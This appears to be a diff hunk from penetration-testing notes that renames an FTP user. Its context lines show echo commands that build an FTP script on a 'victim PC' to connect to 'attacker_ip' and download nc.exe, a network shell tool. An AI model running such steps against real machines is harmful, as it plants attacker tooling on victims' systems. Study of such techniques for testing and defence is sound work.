@@ -45,7 +45,7 @@ In attacker PC, run "setup-ftp"
 
 In victim PC, use "echo" to create a file with FTP commands
 * echo open attacker_ip 21> ftp.txt
-* echo USER ftp_user >> ftp.txt
+* echo USER ftpuser >> ftp.txt
 * echo ftp>> ftp.txt
 * echo bin >> ftp.txt
 * echo GET nc.exe >> ftp.txt
